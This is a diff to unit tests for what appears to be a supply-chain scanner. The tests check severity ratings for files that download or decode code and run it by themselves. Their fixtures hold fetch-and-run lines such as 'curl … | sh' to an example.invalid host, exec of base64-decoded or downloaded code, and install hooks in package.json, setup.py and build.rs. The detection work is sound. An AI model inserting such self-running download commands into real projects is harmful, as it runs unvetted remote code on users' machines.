@@ -156,11 +156,40 @@ class Rules(unittest.TestCase):
         get = "subprocess.run(['curl', '-o', 'x', URL])\nos.chmod('x', 0o755)\nsubprocess.run(['./x'])\n"
         self.assertEqual(scan({"setup.py": get})["grade"], "C")
         self.assertEqual(rules(scan({"get.py": get})), set())
-        self.assertEqual(rules(scan({"docs/conf.py": get})), set())
+        self.assertEqual([f["severity"] for f in scan({"docs/conf.py": get})["findings"]], ["medium"])
+        self.assertEqual([f["severity"] for f in scan({"tests/conftest.py": get})["findings"]], ["high"])  # where pytest looks for it
         self.assertEqual(rules(scan({"get.py": get, "a.go": "//go:generate python3 get.py\n"})), set())  # only when you ask for it
         both = scan({"get.py": get, "a.go": "//go:generate python3 get.py\n", "package.json": '{"scripts": {"install": "python3 get.py"}}'})
         self.assertIn("build-download", rules(both))
         self.assertEqual([f["severity"] for f in scan({"tests/conftest.py": "os.system('node x.js')\n"})["findings"]], ["low"])
+
+    def test_downloaded_or_decoded_code_that_runs_by_itself(self):
+        pipe = "curl -s https://example.invalid/a | sh"
+        quoted = 'sh -c "$(curl -s https://example.invalid/a)"'
+        for severity, rule, files in (
+            ("high", "pipe-to-shell", {"build.rs": 'Command::new("sh").arg("-c").arg("%s");' % pipe}),
+            ("high", "pipe-to-shell", {"setup.py": "import subprocess\nsubprocess.run('%s', shell=True)\n" % pipe}),
+            ("high", "pipe-to-shell", {"package.json": json.dumps({"scripts": {"postinstall": pipe}})}),
+            ("high", "pipe-to-shell", {"package.json": json.dumps({"scripts": {"install": quoted}}, indent=2)}),
+            ("high", "pipe-to-shell", {"composer.json": json.dumps({"scripts": {"post-install-cmd": pipe}})}),
+            ("high", "pipe-to-shell", {"a.csproj": '<Exec Command="%s" />' % pipe}),
+            ("high", "pipe-to-shell", {"tests/get.sh": pipe, ".pre-commit-config.yaml": "  entry: sh tests/get.sh\n"}),
+            ("medium", "pipe-to-shell", {"Makefile": "all:\n\t%s\n" % pipe}),
+            ("medium", "pipe-to-shell", {"justfile": "a:\n  %s\n" % pipe}),
+            ("medium", "pipe-to-shell", {"Dockerfile": "RUN %s\n" % pipe}),
+            ("medium", "pipe-to-shell", {".devcontainer/devcontainer.json": json.dumps({"postCreateCommand": pipe})}),
+            ("medium", "pipe-to-shell", {"package.json": json.dumps({"scripts": {"test": pipe}})}),
+            ("medium", "pipe-to-shell", {"install.sh": pipe}),
+            ("low", "pipe-to-shell", {"examples/Makefile": "all:\n\t%s\n" % pipe}),
+            ("high", "decode-and-run", {"setup.py": "exec(base64.b64decode('YQ=='))\n"}),
+            ("high", "decode-and-run", {"tests/conftest.py": "exec(base64.b64decode('YQ=='))\n"}),
+            ("high", "build-download", {"setup.py": "exec(urlopen('https://example.invalid/a').read())\n"}),
+            ("high", "build-download", {"setup.py": "code = urlopen('https://example.invalid/a').read()\nexec(code)\n"}),
+            ("high", "build-download", {"build.rs": 'Command::new("curl").args(["-o", "/tmp/a", URL]);\nCommand::new("sh").arg("/tmp/a");'}),
+            ("medium", "setup-py", {"setup.py": "exec(open('version.py').read())\nurlopen(URL)\n"}),
+        ):
+            with self.subTest(files=files):
+                self.assertEqual([(f["severity"], f["rule"]) for f in scan(files)["findings"]], [(severity, rule)])
 
     def test_main_language(self):
         report = scan({"a.py": "a = 1\n" * 30, "b.rs": "// b\n" * 10, "docs/c.js": "c()\n" * 999})
